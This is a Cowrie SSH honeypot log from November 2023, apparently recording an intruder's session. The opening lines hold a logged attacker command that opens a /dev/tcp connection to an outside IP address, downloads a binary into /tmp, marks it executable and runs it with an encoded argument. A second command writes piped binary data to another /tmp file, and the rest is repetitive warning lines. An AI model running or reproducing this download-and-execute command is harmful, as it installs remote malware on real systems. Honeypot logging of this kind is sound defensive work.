+2023-11-03T19:58:07.298919Z [HoneyPotSSHTransport,637,112.74.76.113] CMD: nohup bash -c "exec 6<>/dev/tcp/150.223.26.73/60101 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/4BbDHLJUWe && chmod +x /tmp/4BbDHLJUWe && /tmp/4BbDHLJUWe iBLxIMnSmJIoGjEHL4ac1dYi9hL7+AvpI9PQhI0rBy4BKYac1dYh8BL9/hz+JMncmJIqADoCKI2Z1scj8gLn+wD0PNXThIsrDjYEKYybxdMl6QP58Bz2ItfLmI4pDjYEKY+exdYi9hz6/RzxJsnWk4YuBDEALJye0Mkj8wDn+gDpINTdkIooBTENOI2Y18kj9gbn+wD1PNbUnoYuBDEFLZyb3dU8/wTn+Ar/PNLfnIwpBzkULZKY0NU89QDn8Ab9JNfUmY44BTEFNo6Z1ckj/gHn+AX+KNHVm40pFDMNNo2a0Mkj/gHn+wL0KNHVm4wuFDUGNo6Zy94g6QD98wT3I9TRio0gBi4MLpKb3d888Qj/+QP1JsfTmpIqBTAaKo2Yy9Eg/QT5+AP1MtXVnZIpATQaKo2dy9Yk8gj/+QPzJ8fUmI42BTEANo6Y18kj9gbz/wL2I9LFnok2AjYaKYmdy9Yi/QT5+Ab/MtbXmpIqAS4FKouE1NUo8QL4/QfnINfShI0tAC4GKYuE1NEn/QT5+AbyMtbdmJIgAi4FIISE0N0k9wP68BL2ItHLm442BTAMNo6a0N0k9wP9+BL1I97Lm4gtGjEHK5Kf1N0k9wP6/hL2JtDLm4QqGjEDK5Kb3dQo8QL4+APnJ97LmYo2BTYMNo2a090k9wP78RL2Id7Lm4ktGjMaKoyQ09cj9Qbp/QHpI9TQhI0tGjIAKoac1dYi9hL7+wHpKtTLm4gvGjIAL4ac1dYh/hL9/Bz2JtXLmY42BjMMIoqa1NYr5wP7+Bz2K9HLm4UrGjIEIYac1dYj90FtNgP3+sogXT/BC0WcYB8QEfFfiLms" &
+2023-11-03T19:58:07.300421Z [HoneyPotSSHTransport,637,112.74.76.113] Command found: nohup bash -c exec 6<>/dev/tcp/150.223.26.73/60101 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/4BbDHLJUWe && chmod +x /tmp/4BbDHLJUWe && /tmp/4BbDHLJUWe iBLxIMnSmJIoGjEHL4ac1dYi9hL7+AvpI9PQhI0rBy4BKYac1dYh8BL9/hz+JMncmJIqADoCKI2Z1scj8gLn+wD0PNXThIsrDjYEKYybxdMl6QP58Bz2ItfLmI4pDjYEKY+exdYi9hz6/RzxJsnWk4YuBDEALJye0Mkj8wDn+gDpINTdkIooBTENOI2Y18kj9gbn+wD1PNbUnoYuBDEFLZyb3dU8/wTn+Ar/PNLfnIwpBzkULZKY0NU89QDn8Ab9JNfUmY44BTEFNo6Z1ckj/gHn+AX+KNHVm40pFDMNNo2a0Mkj/gHn+wL0KNHVm4wuFDUGNo6Zy94g6QD98wT3I9TRio0gBi4MLpKb3d888Qj/+QP1JsfTmpIqBTAaKo2Yy9Eg/QT5+AP1MtXVnZIpATQaKo2dy9Yk8gj/+QPzJ8fUmI42BTEANo6Y18kj9gbz/wL2I9LFnok2AjYaKYmdy9Yi/QT5+Ab/MtbXmpIqAS4FKouE1NUo8QL4/QfnINfShI0tAC4GKYuE1NEn/QT5+AbyMtbdmJIgAi4FIISE0N0k9wP68BL2ItHLm442BTAMNo6a0N0k9wP9+BL1I97Lm4gtGjEHK5Kf1N0k9wP6/hL2JtDLm4QqGjEDK5Kb3dQo8QL4+APnJ97LmYo2BTYMNo2a090k9wP78RL2Id7Lm4ktGjMaKoyQ09cj9Qbp/QHpI9TQhI0tGjIAKoac1dYi9hL7+wHpKtTLm4gvGjIAL4ac1dYh/hL9/Bz2JtXLmY42BjMMIoqa1NYr5wP7+Bz2K9HLm4UrGjIEIYac1dYj90FtNgP3+sogXT/BC0WcYB8QEfFfiLms &
+2023-11-03T19:58:07.303327Z [HoneyPotSSHTransport,637,112.74.76.113] CMD: head -c 1415232 > /tmp/nphhtJfHbi
+2023-11-03T19:58:07.303817Z [HoneyPotSSHTransport,637,112.74.76.113] Command found: head -c 1415232 > /tmp/nphhtJfHbi
+2023-11-03T19:58:08.186790Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187017Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187110Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187191Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187267Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187351Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187426Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187507Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187577Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187646Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.187838Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188074Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188160Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188229Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188464Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xb6'
+2023-11-03T19:58:08.188550Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188620Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188701Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188796Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.188868Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189031Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189119Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189204Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189273Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189356Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189462Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189534Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189603Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189673Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189742Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189851Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189919Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.189999Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190066Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190156Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190238Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190320Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190389Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190458Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190622Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.190800Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191097Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191193Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191270Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191343Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191428Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191501Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191571Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191641Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191711Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191780Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191864Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.191933Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192044Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192114Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192196Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192266Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192336Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192405Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192474Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192555Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192622Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192689Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192762Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.192945Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193045Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193124Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193196Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193279Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193348Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193415Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193575Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193672Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193745Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193823Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193896Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.193966Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196349Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196452Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196533Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196609Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196695Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196773Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.196846Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xe0'
+2023-11-03T19:58:08.196917Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x87'
+2023-11-03T19:58:08.197084Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197165Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197234Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197299Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197364Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197445Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197603Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197689Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197772Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197846Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.197953Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198025Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198209Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198307Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198383Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198553Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198638Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198710Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198779Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198873Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.198941Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199009Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199076Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199157Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199221Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199284Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199347Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199410Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xc0'
+2023-11-03T19:58:08.199482Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xa0'
+2023-11-03T19:58:08.199547Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199610Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199673Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199736Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199798Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199861Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.199939Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xc0'
+2023-11-03T19:58:08.200053Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xa0'
+2023-11-03T19:58:08.200123Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.200190Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.200272Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.200336Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.200399Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.200816Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x96'
+2023-11-03T19:58:08.201259Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.201379Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.201463Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.201539Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.201612Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.201834Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x96'
+2023-11-03T19:58:08.201936Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202013Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202087Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202178Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202262Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202327Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202509Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202597Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202671Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202743Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202839Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.202910Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203080Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\xe5'
+2023-11-03T19:58:08.203328Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203410Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203488Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203556Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203621Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203687Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203751Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203830Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.203899Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204019Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204093Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204174Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204239Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204303Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204367Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204447Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204528Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204597Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204667Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204749Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204823Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.204928Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205011Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205081Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205150Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205219Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205288Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205357Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205426Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205495Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205591Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205655Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205719Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205782Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205851Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205915Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.205977Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206040Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206102Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206171Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206249Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206315Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206382Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206763Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
+2023-11-03T19:58:08.206853Z [cowrie.shell.protocol.HoneyPotInteractiveProtocol#warn] Received unhandled keyID: b'\x00'
